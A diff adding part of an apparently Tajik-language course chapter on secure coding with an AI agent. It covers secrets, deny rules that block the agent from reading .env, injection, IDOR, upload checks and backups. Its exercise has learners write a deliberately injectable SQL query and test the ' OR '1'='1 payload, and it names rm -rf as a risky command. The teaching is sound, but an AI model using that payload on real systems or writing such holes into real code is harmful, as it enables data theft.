+3. Пакетҳои шубҳанок ё кӯҳна дар requirements.txt.
+<b>Формат:</b> барои ҳар мушкил — сатҳ (Critical/High/Medium/Low), файл:сатр,
+сенарияи ҳамла қадам ба қадам, ислоҳи пешниҳодӣ. Агар мутмаин набошӣ,
+онро ҳамчун «тахминӣ» қайд кун — тахминро ҳамчун факт нишон надеҳ.</div>
+  </div>
+  <div class="prompt">
+    <div class="ph"><span>ПРОМПТ 10.3 · БОРГУЗОРИИ ФАЙЛ</span><span>расми усто</span></div>
+    <div class="pb">Барои маъмур боргузории сурати усто соз. Талабот: танҳо JPG, PNG,
+WEBP; андозаи ҳадди аксар 2 МБ; санҷиши мундариҷа бо Pillow, на танҳо
+пасванд; номи файл — UUID, на номи корбар; нигоҳдорӣ дар папкаи
+uploads/ берун аз папкаи код; танҳо нақши admin. Тестҳо: файли .php бо
+номи photo.jpg, файли 5 МБ, корбари одӣ — ҳама бояд рад шаванд.</div>
+  </div>
+
+  <h2>Хатоҳои маъмули навкорон</h2>
+  <div class="mistakes">
+    <div class="m"><div class="x">1</div><div><b>Сирҳо дар промпт ва код.</b> <span class="fix">Танҳо номи тағйирёбанда; қиматҳо дар <code>.env</code>; <code>deny</code> барои хондани <code>.env</code>.</span></div></div>
+    <div class="m"><div class="x">2</div><div><b>Нест кардани сир аз код ба ҷои иваз кардан.</b> Сир дар таърихи Git мемонад. <span class="fix">Аввал rotation дар хидмат, баъд тоза кардан.</span></div></div>
+    <div class="m"><div class="x">3</div><div><b>Танҳо Authentication.</b> «Ворид шуд — пас ҳама чиз мумкин». <span class="fix">Санҷиши соҳибият дар ҳар дархост; санҷиш бо ду ҳисоб.</span></div></div>
+    <div class="m"><div class="x">4</div><div><b>Хомӯш кардани ҳифз барои «ислоҳи» хато.</b> CSRF хомӯш, CORS <code>*</code>, <code>|safe</code>. <span class="fix">Хато бояд ислоҳ шавад, на ҳифз.</span></div></div>
+    <div class="m"><div class="x">5</div><div><b>Тасдиқи фармонҳо бе хондан.</b> <code>rm -rf</code> бо роҳи нодуруст. <span class="fix">Ҳар фармони нест кардан ва фармони production-ро бихонед; <code>deny</code>-қоидаҳо.</span></div></div>
+    <div class="m"><div class="x">6</div><div><b><code>bypassPermissions</code> дар компютери асосӣ.</b> <span class="fix">Танҳо дар контейнер ё VM-и ҷудогона.</span></div></div>
+    <div class="m"><div class="x">7</div><div><b>Backup-е, ки ҳеҷ гоҳ санҷида нашудааст.</b> <span class="fix">Машқи барқароркунӣ ҳар моҳ.</span></div></div>
+  </div>
+
+  <h2>Санҷиши дониш</h2>
+  <div class="done">
+    <span class="label">Агар ба ин саволҳо ҷавоб дода тавонед, бобро аз худ кардаед</span>
+    <ul class="check">
+      <li>Чаро сирҳо набояд дар промпт, код ва Git бошанд? Агар сир ифшо шуд, аввалин амал чист?</li>
+      <li>Фарқи <code>.env</code> ва <code>.env.example</code> чист? Чӣ гуна хондани <code>.env</code>-ро барои агент манъ кардан мумкин аст?</li>
+      <li>SQL Injection, XSS ва CSRF-ро бо як ҷумла шарҳ диҳед ва барои ҳар кадом ҳифзи асосиро номбар кунед.</li>
+      <li>Фарқи Authentication ва Authorization чист? IDOR чист?</li>
+      <li>Чаро MD5 ва SHA-256 барои паролҳо мувофиқ нестанд?</li>
+      <li>Панҷ қоидаи боргузории бехатари файлҳоро гӯед.</li>
+      <li>Кадом фармонҳоро ҳеҷ гоҳ бе хондан тасдиқ кардан мумкин нест? <code>bypassPermissions</code> кай иҷозат аст?</li>
+      <li>Қоидаи 3-2-1 чист ва чаро backup бояд санҷида шавад?</li>
+    </ul>
+  </div>
+
+  <h2>Супориши амалӣ</h2>
+  <div class="box task">
+    <span class="label">Супориш</span>
+    <ol>
+      <li>Дар лоиҳаи омӯзишии худ <code>.env</code>, <code>.env.example</code> ва <code>.claude/settings.json</code> бо қоидаҳои <code>deny</code>-и боло созед. Санҷед: аз агент хоҳиш кунед, ки <code>.env</code>-ро хонад — ӯ бояд манъ шавад.</li>
+      <li>Функсияи ҷустуҷӯи мизоҷро қасдан осебпазир нависед (SQL бо f-string) ва ҳамлаи <code>' OR '1'='1</code>-ро санҷед. Баъд онро бо параметрҳо ислоҳ кунед ва тест нависед.</li>
+      <li>Бо ду ҳисоб IDOR-ро дар саҳифаи навбат санҷед.</li>
+      <li>Промпти 10.2-ро дар сессияи нав иҷро кунед ва ҳисоботро бо рӯйхати санҷиши ин боб муқоиса кунед.</li>
+      <li>Backup-и базаро созед ва барқароркуниро дар нусхаи алоҳида санҷед.</li>
+    </ol>
+  </div>
+</section>
